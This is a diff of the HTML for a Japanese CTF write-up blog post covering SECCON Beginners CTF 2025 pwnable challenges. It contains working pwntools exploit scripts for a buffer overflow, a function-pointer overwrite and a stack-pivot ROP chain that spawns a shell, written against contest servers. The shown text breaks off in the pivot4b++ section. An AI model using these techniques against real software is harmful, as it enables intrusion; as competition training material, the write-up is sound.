@@ -1,103 +1,127 @@
+
 <!DOCTYPE html>
-<html lang="en">
+<html lang="ja" data-theme="dark">
 
 <head>
-    <title>Figaro&#x27;s Blog</title>
+    <meta charset="UTF-8"><meta http-equiv="Content-Security-Policy"
+content="default-src 'self';font-src 'self' data:;img-src 'self' https://* data:;media-src 'self';style-src 'self';frame-src player.vimeo.com https://www.youtube-nocookie.com;connect-src 'self';script-src 'self'">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <meta name="base" content="https://figaro-san.github.io">
+
     
-    <meta http-equiv="content-type" content="text/html; charset=utf-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1">
-    <meta name="robots" content="noodp"/>
+    <title>Figaro&#39;s Blog • SECCON Beginners CTF 2025 writeup</title>
+
+    
+    
+        <link rel="icon" href="https://figaro-san.github.io/butterfly.jpg"/>
+    
+    
+
+    
+    
+
+    
+    
+    
+        
+            <link rel="stylesheet" href="https://figaro-san.github.io/custom_subset.css?h=0b9535a28bc3d5bf2321">
+        
+    
+
+    
+        <link rel="stylesheet" href="https://figaro-san.github.io/giallo.css?h=9293c4e140e8ce94448f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/main.css?h=bb64d60212f7ef93597f" />
+        <link rel="stylesheet" href="https://figaro-san.github.io/skins/lavender.css?h=31ee0a710ed660d122f6" />
+
+    <meta name="color-scheme" content="dark" />
+        <meta name="description" content="" />
+        <meta property="og:description" content="" />
+
+    
+
+    <meta property="og:title" content="SECCON Beginners CTF 2025 writeup" />
+    <meta property="og:type" content="article" />
+
+    
+<meta property="og:locale" content="ja_JP" />
+
+    <meta property="og:url" content="https://figaro-san.github.io/seccon-beginners-ctf-2025/" /><meta property="og:site_name" content="Figaro&#39;s Blog">
     <meta name="google-site-verification" content="g4e1f-rfOGwL8eft4txNmLdl2trU4nFIKvIdVoXx6V8" />
 
-    <link rel="stylesheet" href="https://figaro-san.github.io/style.css">
-    <link rel="stylesheet" href="https://figaro-san.github.io/color/green.css">
+</head>
 
-        <link rel="stylesheet" href="https://figaro-san.github.io/color/background_dark.css">
-    
-    <link rel="stylesheet" href="https://figaro-san.github.io/font-hack-subset.css">
 
-    <meta name="description" content="">
-
-    <meta property="og:description" content="">
-    <meta property="og:title" content="Figaro's Blog">
-    <meta property="og:type" content="article">
-    <meta property="og:url" content="https://figaro-san.github.io/seccon-beginners-ctf-2025/">
-
-    <meta name="twitter:card" content="summary_large_image">
-    <meta name="twitter:description" content="">
-    <meta name="twitter:title" content="Figaro's Blog">
-    <meta property="twitter:domain" content="figaro-san.github.io">
-    <meta property="twitter:url" content="https://figaro-san.github.io/seccon-beginners-ctf-2025/">
-
-        <link rel="shortcut icon" type="image&#x2F;x-icon" href="/butterfly.jpg">
-    
-    </head>
-
-<body class="">
-<div class="container">
-    
-    <header class="header">
-        <div class="header__inner">
-            <div class="header__logo">
-                    
-                <a href="https://figaro-san.github.io" style="text-decoration: none;">
-                    <div class="logo">
-                      
-                            Figaro&#x27;s Blog
-                        
-                    </div>
-                </a>
-            </div>
+<body dir="ltr">
+    <a href="#main-content" id="skip-link">コンテンツにスキップ</a>
+    <header>
+    <nav class="navbar">
+        <div class="nav-title">
+            <a class="home-title" href="https://figaro-san.github.io/">Figaro&#39;s Blog</a>
         </div>
+            <div class="nav-navs">
+                <ul>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/tags/">tags
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/whoami/">whoami
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/about/">about
+                                </a>
+                            </li>
+                        
+                            <li>
+                                <a class="nav-links no-hover-padding" href="https://figaro-san.github.io/links/">links
+                                </a>
+                            </li>
+                        <li class="menu-icons-container">
+                        <ul class="menu-icons-group">
+                            
+
+                            
+                            
+
+                            </ul>
+                    </li>
+                </ul>
+            </div>
+        
+    </nav>
+</header>
+
+    <div class="content" id="main-content">
 
         
         
-                <nav class="menu">
-            <ul class="menu__inner">
-                <li class="active"><a href="https://figaro-san.github.io">blog</a></li>
-            
-                <li><a href="https://figaro-san.github.io/tags">tags</a></li>
-            
-                <li><a href="https://figaro-san.github.io/whoami">whoami</a></li>
-            
-                <li><a href="https://figaro-san.github.io/about">about</a></li>
-            
-                <li><a href="https://figaro-san.github.io/links">links</a></li>
-            </ul>
-        </nav>
-    
-    
-        
-    </header>
-    
 
-    <div class="content">
-        
-    <div class="post">
-        
-    <h1 class="post-title"><a href="https://figaro-san.github.io/seccon-beginners-ctf-2025/">SECCON Beginners CTF 2025 writeup</a></h1>
-    <div class="post-meta-inline">
-        
-    <span class="post-date">
-            2025-07-29
-        </span>
 
-    </div>
 
-    
-        <span class="post-tags-inline">
-                :: tags:&nbsp;
-                <a class="post-tag" href="https://figaro-san.github.io/tags/ctf/">#CTF</a></span>
-    
 
-        <div class="post-content">
-            <h2 id="korehahe">これは何</h2>
+
+<main>
+    <article class="h-entry">
+        <h1 class="p-name article-title">
+            SECCON Beginners CTF 2025 writeup
+        </h1>
+        <data class="u-url u-uid" value="https://figaro-san.github.io/seccon-beginners-ctf-2025/"></data>
+
+        <ul class="meta"><span class="hidden p-author h-card">
+<a rel="author" href="https://figaro-san.github.io" class="u-url " title=""></a>
+</span>
+<li><time class="dt-published" datetime="2025-07-29">29 7月 2025</time></li><li title="3099 文字"><span class='separator' aria-hidden='true'>•</span>5 分の読了時間</li><li class="tag"><span class='separator' aria-hidden='true'>•</span>Tags:&nbsp;</li><li class="tag"><a class="p-category" href="https://figaro-san.github.io/tags/ctf/">CTF</a></li>
+        </ul><section class="e-content body"><h2 id="korehahe">これは何</h2>
 <p>SECCON Beginners CTF 2025 writeupです。私が参加していた<code>touseki</code>は21位で、私はpwnableを担当していました。私が回答した問題はpwnableのうち3問ですが、<code>pivot4b++</code>も載せておきます。<code>TimeOfControl</code>というかヒープとカーネル問は今後の課題です。</p>
 <h2 id="pet-name">pet_name</h2>
 <p><code>pet_name</code>に対する<code>scanf()</code>が脆弱だったらしく、32バイトより多い入力でBOF。<br />
 この変数の後ろにファイルパスの変数があるので、そこを<code>/home/pwn/flag.txt</code>にするとフラグが見えた。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="c"><span class="giallo-l"><span style="color: #BB9AF7;">char</span><span style="color: #C0CAF5;"> pet_name</span><span style="color: #9ABDF5;">[</span><span style="color: #FF9E64;">32</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">;</span></span>
-<span class="giallo-l"><span style="color: #7AA2F7;">scanf</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&quot;</span><span style="color: #C0CAF5;">%s</span><span style="color: #89DDFF;">&quot;,</span><span> pet_name</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">;</span></span></code></pre>
+<pre class="giallo z-code" ><code data-lang="c"><span class="giallo-l"><span class="z-24">char</span><span class="z-25"> pet_name</span><span class="z-18">[</span><span class="z-33">32</span><span class="z-18">]</span><span class="z-15">;</span></span>
+<span class="giallo-l"><span class="z-13">scanf</span><span class="z-18">(</span><span class="z-15">&quot;</span><span class="z-25">%s</span><span class="z-15">&quot;,</span><span> pet_name</span><span class="z-18">)</span><span class="z-15">;</span></span></code></pre>
 <p>つまり<br />
 <code>AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/home/pwn/flag.txt</code><br />
 を入力として与えれば良い。フラグは忘れた。</p>
@@ -107,7 +131,7 @@
 また、<code>Pet</code>構造体には<code>char sound[32]</code>というメンバがあるが、<code>read(9, pet_A-&gt;sound, 0x32)</code>という自明なBOFが存在する。</p>
 <p>プログラムを実行すると、<code>pet_A-&gt;sound</code>への入力を促されるが、この入力こそ<code>read(0, pet_A-&gt;sound,, 0x32);</code>になっており、<code>0x32 -&gt; 50</code>である。<br />
 <code>pet_A-&gt;sound</code>から<code>pet_B-&gt;speak</code>のオフセットは<code>5*8 = 40bytes</code>あり、そこから+8bytesで上書き可能。</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>--- Pet Hijacking ---</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>--- Pet Hijacking ---</span></span>
 <span class="giallo-l"><span>Your mission: Make Pet speak the secret FLAG!</span></span>
 <span class="giallo-l"></span>
 <span class="giallo-l"><span>[hint] The secret action &#39;speak_flag&#39; is at: 0x64aed3852492</span></span>
@@ -131,18 +155,18 @@
 <span class="giallo-l"><span>0x000064af0487f2f8: 0x0000000000020d11</span></span>
 <span class="giallo-l"></span>
 <span class="giallo-l"><span>Input a new cry for Pet A &gt; </span></span>
-<span class="giallo-l"><span>---------------------------------</span></span></code></pre><pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
+<span class="giallo-l"><span>---------------------------------</span></span></code></pre><pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">file</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./chall</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">file</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">pet-sound.challenges.beginners.seccon.jp</span><span style="color: #89DDFF;">&#39;,</span><span style="color: #FF9E64;"> 9090</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-25">file</span><span class="z-15"> = &#39;</span><span class="z-20">./chall</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-25">file</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">pet-sound.challenges.beginners.seccon.jp</span><span class="z-15">&#39;,</span><span class="z-33"> 9090</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">at: </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>speak_flag</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;\n&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 16</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;speak_flag: </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">speak_flag</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A &gt; </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">A</span><span style="color: #89DDFF;">&#39;*</span><span style="color: #FF9E64;">40</span><span style="color: #89DDFF;"> +</span><span style="color: #7AA2F7;"> p64</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">speak_flag</span><span style="color: #9ABDF5;">))</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">interactive</span><span style="color: #9ABDF5;">()</span></span></code></pre><h2 id="pivot4b">pivot4b</h2>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">at: </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>speak_flag</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;\n&#39;</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-33"> 16</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;speak_flag: </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">speak_flag</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">A &gt; </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">A</span><span class="z-15">&#39;*</span><span class="z-33">40</span><span class="z-15"> +</span><span class="z-13"> p64</span><span class="z-18">(</span><span class="z-25">speak_flag</span><span class="z-18">))</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">interactive</span><span class="z-18">()</span></span></code></pre><h2 id="pivot4b">pivot4b</h2>
 <p>ASLRが効いている。PIEとカナリアは効いていない。<br />
 <code>char message[0x30]</code>があり、そのアドレスがリークしている。<br />
 また、<code>message[0x30]</code>に対して、<code>read(0, message, sizeof(message) + 0x10);</code>がある。<br />
@@ -150,7 +174,7 @@
 <p><code>0x42</code>は私の<code>B*8</code>の入力、<code>0x00007ffff7db86b5</code>が<code>main</code>が使うリターンアドレス。<br />
 <code>offset = 7*8 = 56bytes</code><br />
 <code>overwrite_retaddr = 56+8 = 64bytes</code></p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>0x7fffffffe130: 0x4242424242424242      0x00007ffff7f7850a</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>0x7fffffffe130: 0x4242424242424242      0x00007ffff7f7850a</span></span>
 <span class="giallo-l"><span>0x7fffffffe140: 0x00007fffffffe180      0x00007ffff7e204b1</span></span>
 <span class="giallo-l"><span>0x7fffffffe150: 0x0000000000000000      0x00007ffff7fe49a0</span></span>
 <span class="giallo-l"><span>0x7fffffffe160: 0x00007fffffffe200      0x00007ffff7db86b5</span></span></code></pre>
@@ -160,55 +184,55 @@ stack pivotingは退避されたrbpに、rspにセットしたい値を書き込
 次に正規のretに引き取らせたいアドレス、今回はもう一度<code>leave; ret</code>したいのでこのアドレスを設定する。<br />
 <code>leave; ret</code>が実行されると、<code>mov rsp, rbp</code>が最初に走るため、<code>rsp</code>が先程上書きしておいたsaved-rbpの位置にある値に変わっている。<br />
 このため、<code>leave; ret</code>を構成する命令の2つ目である、<code>pop rbp</code>が、saved-rbpの位置に書き込んでおいたアドレスから始まる(今回は<code>message</code>の先頭から始まる &amp; <code>message</code>は攻撃者の入力バッファなので、payloadの先頭でもある)</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="python"><span class="giallo-l"><span style="color: #7DCFFF;">from</span><span> pwn</span><span style="color: #7DCFFF;"> import</span><span style="color: #89DDFF;"> *</span></span>
+<pre class="giallo z-code" ><code data-lang="python"><span class="giallo-l"><span class="z-14">from</span><span> pwn</span><span class="z-14"> import</span><span class="z-15"> *</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">file</span><span style="color: #89DDFF;"> = &#39;</span><span style="color: #9ECE6A;">./chall</span><span style="color: #89DDFF;">&#39;</span></span>
-<span class="giallo-l"><span>elf</span><span style="color: #89DDFF;"> =</span><span> context</span><span style="color: #89DDFF;">.</span><span>binary</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> ELF</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">file</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> remote</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">pivot4b.challenges.beginners.seccon.jp</span><span style="color: #89DDFF;">&#39;,</span><span style="color: #FF9E64;"> 12300</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;">#p = process(file)</span></span>
+<span class="giallo-l"><span class="z-25">file</span><span class="z-15"> = &#39;</span><span class="z-20">./chall</span><span class="z-15">&#39;</span></span>
+<span class="giallo-l"><span>elf</span><span class="z-15"> =</span><span> context</span><span class="z-15">.</span><span>binary</span><span class="z-15"> =</span><span class="z-13"> ELF</span><span class="z-18">(</span><span class="z-25">file</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15"> =</span><span class="z-13"> remote</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">pivot4b.challenges.beginners.seccon.jp</span><span class="z-15">&#39;,</span><span class="z-33"> 12300</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i">#p = process(file)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #FF9E64;">LEAVE_RET</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">0000000000401211</span></span>
-<span class="giallo-l"><span style="color: #FF9E64;">POP_RDI_RET</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">000000000040117a</span></span>
-<span class="giallo-l"><span style="color: #FF9E64;">RET</span><span style="color: #89DDFF;"> =</span><span style="color: #BB9AF7;"> 0x</span><span style="color: #FF9E64;">000000000040101a</span></span>
+<span class="giallo-l"><span class="z-33">LEAVE_RET</span><span class="z-15"> =</span><span class="z-24"> 0x</span><span class="z-33">0000000000401211</span></span>
+<span class="giallo-l"><span class="z-33">POP_RDI_RET</span><span class="z-15"> =</span><span class="z-24"> 0x</span><span class="z-33">000000000040117a</span></span>
+<span class="giallo-l"><span class="z-33">RET</span><span class="z-15"> =</span><span class="z-24"> 0x</span><span class="z-33">000000000040101a</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">message: </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>message_addr</span><span style="color: #89DDFF;"> =</span><span style="color: #0DB9D7;"> int</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;\n&#39;</span><span style="color: #9ABDF5;">)</span><span style="color: #89DDFF;">,</span><span style="color: #FF9E64;"> 16</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">print</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">f</span><span style="color: #9ECE6A;">&#39;message address: </span><span style="color: #BB9AF7;">{</span><span style="color: #0DB9D7;">hex</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">message_addr</span><span style="color: #9ABDF5;">)</span><span style="color: #BB9AF7;">}</span><span style="color: #9ECE6A;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">message: </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>message_addr</span><span class="z-15"> =</span><span class="z-1"> int</span><span class="z-18">(</span><span class="z-25">p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;\n&#39;</span><span class="z-18">)</span><span class="z-15">,</span><span class="z-33"> 16</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">print</span><span class="z-18">(</span><span class="z-24">f</span><span class="z-20">&#39;message address: </span><span class="z-24">{</span><span class="z-1">hex</span><span class="z-18">(</span><span class="z-25">message_addr</span><span class="z-18">)</span><span class="z-24">}</span><span class="z-20">&#39;</span><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span style="color: #51597D;font-style: italic;"># 今回は64bytesピッタリなのでパディングが必要なかった</span></span>
-<span class="giallo-l"><span>payload</span><span style="color: #89DDFF;"> =</span><span style="color: #7AA2F7;"> flat</span><span style="color: #9ABDF5;">(</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    0x</span><span style="color: #FF9E64;">0</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;">                # leave (pop rbp)     message+0x00-0x07</span></span>
-<span class="giallo-l"><span style="color: #FF9E64;">    POP_RDI_RET</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;">        # ret                 message+0x08-0x0f</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    message_addr</span><span style="color: #89DDFF;">+</span><span style="color: #BB9AF7;">0x</span><span style="color: #FF9E64;">28</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;">  # pop rdi             message+0x10-0x17</span></span>
-<span class="giallo-l"><span style="color: #FF9E64;">    RET</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;">                # for movaps          message+0x18-0x1f</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    elf</span><span style="color: #89DDFF;">.</span><span style="color: #C0CAF5;">plt</span><span style="color: #9ABDF5;">[</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">system</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">]</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;">  # ret                 message+0x20-0x27</span></span>
-<span class="giallo-l"><span style="color: #BB9AF7;">    b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">/bin/sh</span><span style="color: #89DDFF;">\x00&#39;,</span><span style="color: #51597D;font-style: italic;">     # &lt;-rdi               message+0x28-0x2f</span></span>
-<span class="giallo-l"><span style="color: #C0CAF5;">    message_addr</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;">       # overwrite saved-rbp message+0x30-0x37</span></span>
-<span class="giallo-l"><span style="color: #FF9E64;">    LEAVE_RET</span><span style="color: #89DDFF;">,</span><span style="color: #51597D;font-style: italic;">          # overwrite ret_addr  message+0x38-0x3f</span></span>
-<span class="giallo-l"><span style="color: #9ABDF5;">)</span></span>
+<span class="giallo-l"><span class="z-5 z-i"># 今回は64bytesピッタリなのでパディングが必要なかった</span></span>
+<span class="giallo-l"><span>payload</span><span class="z-15"> =</span><span class="z-13"> flat</span><span class="z-18">(</span></span>
+<span class="giallo-l"><span class="z-24">    0x</span><span class="z-33">0</span><span class="z-15">,</span><span class="z-5 z-i">                # leave (pop rbp)     message+0x00-0x07</span></span>
+<span class="giallo-l"><span class="z-33">    POP_RDI_RET</span><span class="z-15">,</span><span class="z-5 z-i">        # ret                 message+0x08-0x0f</span></span>
+<span class="giallo-l"><span class="z-25">    message_addr</span><span class="z-15">+</span><span class="z-24">0x</span><span class="z-33">28</span><span class="z-15">,</span><span class="z-5 z-i">  # pop rdi             message+0x10-0x17</span></span>
+<span class="giallo-l"><span class="z-33">    RET</span><span class="z-15">,</span><span class="z-5 z-i">                # for movaps          message+0x18-0x1f</span></span>
+<span class="giallo-l"><span class="z-25">    elf</span><span class="z-15">.</span><span class="z-25">plt</span><span class="z-18">[</span><span class="z-15">&#39;</span><span class="z-20">system</span><span class="z-15">&#39;</span><span class="z-18">]</span><span class="z-15">,</span><span class="z-5 z-i">  # ret                 message+0x20-0x27</span></span>
+<span class="giallo-l"><span class="z-24">    b</span><span class="z-15">&#39;</span><span class="z-20">/bin/sh</span><span class="z-15">\x00&#39;,</span><span class="z-5 z-i">     # &lt;-rdi               message+0x28-0x2f</span></span>
+<span class="giallo-l"><span class="z-25">    message_addr</span><span class="z-15">,</span><span class="z-5 z-i">       # overwrite saved-rbp message+0x30-0x37</span></span>
+<span class="giallo-l"><span class="z-33">    LEAVE_RET</span><span class="z-15">,</span><span class="z-5 z-i">          # overwrite ret_addr  message+0x38-0x3f</span></span>
+<span class="giallo-l"><span class="z-18">)</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvuntil</span><span style="color: #9ABDF5;">(</span><span style="color: #BB9AF7;">b</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">&gt; </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span style="color: #0DB9D7;">input</span><span style="color: #9ABDF5;">(</span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ECE6A;">ready: </span><span style="color: #89DDFF;">&#39;</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">sendline</span><span style="color: #9ABDF5;">(</span><span style="color: #C0CAF5;">payload</span><span style="color: #9ABDF5;">)</span></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">recvline</span><span style="color: #9ABDF5;">()</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvuntil</span><span class="z-18">(</span><span class="z-24">b</span><span class="z-15">&#39;</span><span class="z-20">&gt; </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span class="z-1">input</span><span class="z-18">(</span><span class="z-15">&#39;</span><span class="z-20">ready: </span><span class="z-15">&#39;</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">sendline</span><span class="z-18">(</span><span class="z-25">payload</span><span class="z-18">)</span></span>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">recvline</span><span class="z-18">()</span></span>
 <span class="giallo-l"></span>
-<span class="giallo-l"><span>p</span><span style="color: #89DDFF;">.</span><span style="color: #7AA2F7;">interactive</span><span style="color: #9ABDF5;">()</span></span></code></pre>
+<span class="giallo-l"><span>p</span><span class="z-15">.</span><span class="z-13">interactive</span><span class="z-18">()</span></span></code></pre>
 <p>フラグ: <code>ctf4b{7h3_57ack_c4n_b3_wh3r3v3r_y0u_l1k3}</code></p>
 <h2 id="pivot4b-1">pivot4b++</h2>
 <p>相変わらず<code>0x40</code>までの入力が認められている</p>
-<pre class="giallo" style="color: #A9B1D6; background-color: #1A1B26;"><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; x/50gx $rsp</span></span>
+<pre class="giallo z-code" ><code data-lang="plain"><span class="giallo-l"><span>pwndbg&gt; x/50gx $rsp</span></span>
 <span class="giallo-l"><span>0x7fffffffe190: 0x4242424242424242      0x000000000000000a</span></span>
 <span class="giallo-l"><span>0x7fffffffe1a0: 0x0000000000000000      0x0000000000000000</span></span>
 <span class="giallo-l"><span>0x7fffffffe1b0: 0x0000000000000000      0x00007ffff7ffd000 &lt;- rtld_global</span></span>
 <span class="giallo-l"><span>0x7fffffffe1c0: 0x00007fffffffe1d0      0x000055555555522b &lt;- retaddr</span></span>
 <span class="giallo-l"><span>0x7fffffffe1d0: 0x00007fffffffe270      0x00007ffff7db86b5</span></span>
